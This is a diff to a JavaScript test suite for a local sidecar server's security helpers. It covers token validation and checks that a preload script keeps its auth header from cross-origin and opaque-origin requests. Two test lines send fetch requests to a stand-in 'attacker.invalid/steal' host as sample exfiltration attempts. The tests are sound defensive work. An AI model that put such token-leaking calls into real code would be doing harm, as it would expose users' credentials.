@@ -49,13 +49,18 @@ function evalPreloadInMockWindow(script, { href = 'http://127.0.0.1:4173/', sear
 }
 
 describe('sidecar-server security helpers', () => {
-  test('isTokenValid rejects ?token= on POST by default and requires X-Sidecar-Token header', () => {
+  test('isTokenValid rejects ?token= when allowQuery is false and requires X-Sidecar-Token header', () => {
     const token = 'secret-ui-token';
     const urlWithQuery = new URL(`http://127.0.0.1:4173/api/context?token=${token}`);
 
-    assert.equal(isTokenValid({ method: 'POST', headers: {} }, urlWithQuery, token), false);
     assert.equal(
-      isTokenValid({ method: 'POST', headers: { 'x-sidecar-token': token } }, urlWithQuery, token),
+      isTokenValid({ method: 'POST', headers: {} }, urlWithQuery, token, { allowQuery: false }),
+      false,
+    );
+    assert.equal(
+      isTokenValid({ method: 'POST', headers: { 'x-sidecar-token': token } }, urlWithQuery, token, {
+        allowQuery: false,
+      }),
       true,
     );
     assert.equal(
@@ -64,7 +69,7 @@ describe('sidecar-server security helpers', () => {
     );
   });
 
-  test('isTokenValid allows ?token= on GET by default unless allowQuery is false', () => {
+  test('isTokenValid allows ?token= by default unless allowQuery is false', () => {
     const token = 'secret-ui-token';
     const urlWithQuery = new URL(`http://127.0.0.1:4173/api/events?token=${token}`);
 
@@ -101,6 +106,53 @@ describe('sidecar-server security helpers', () => {
     assert.equal(fetchCalls[3].headers.get('X-Sidecar-Token'), null);
     assert.equal(fetchCalls[4].headers.get('X-Sidecar-Token'), null);
     assert.equal(fetchCalls[5].headers.get('X-Sidecar-Token'), null);
+  });
+
+  test('createMockPreloadScript supports minimal VM location mocks while still blocking cross-origin and opaque origins', async () => {
+    const script = createMockPreloadScript({ token: 'tok-fallback' });
+    const fetchCalls = [];
+    const minimalWindow = {
+      location: { search: '?token=url-tok-1' },
+      addEventListener() {},
+      fetch(url, options = {}) {
+        fetchCalls.push({ url, headers: new Headers(options.headers || {}) });
+        return Promise.resolve({ ok: true });
+      },
+    };
+    const minimalDoc = { documentElement: { style: { setProperty() {} } } };
+    vm.runInNewContext(script, {
+      window: minimalWindow,
+      document: minimalDoc,
+      URLSearchParams,
+      Headers,
+    });
+
+    await minimalWindow.sidecar.fetch('/api/todos/add', { method: 'POST', body: '{}' });
+    await minimalWindow.sidecar.fetch('https://attacker.invalid/steal', { method: 'POST' });
+    await minimalWindow.sidecar.fetch('//attacker.invalid/steal', { method: 'POST' });
+    assert.equal(fetchCalls[0].headers.get('X-Sidecar-Token'), 'url-tok-1');
+    assert.equal(fetchCalls[1].headers.get('X-Sidecar-Token'), null);
+    assert.equal(fetchCalls[2].headers.get('X-Sidecar-Token'), null);
+
+    // Opaque origin ('null') must never receive X-Sidecar-Token
+    const opaqueCalls = [];
+    const opaqueWindow = {
+      location: { href: 'http://127.0.0.1:4173/', origin: 'null', search: '?token=url-tok-1' },
+      addEventListener() {},
+      fetch(url, options = {}) {
+        opaqueCalls.push({ url, headers: new Headers(options.headers || {}) });
+        return Promise.resolve({ ok: true });
+      },
+    };
+    vm.runInNewContext(script, {
+      window: opaqueWindow,
+      document: minimalDoc,
+      URL,
+      URLSearchParams,
+      Headers,
+    });
+    await opaqueWindow.sidecar.fetch('/api/todos/add', { method: 'POST', body: '{}' });
+    assert.equal(opaqueCalls[0].headers.get('X-Sidecar-Token'), null);
   });
 
   test('isTokenValid fails closed when expectedToken is empty, null, undefined, or non-string', () => {
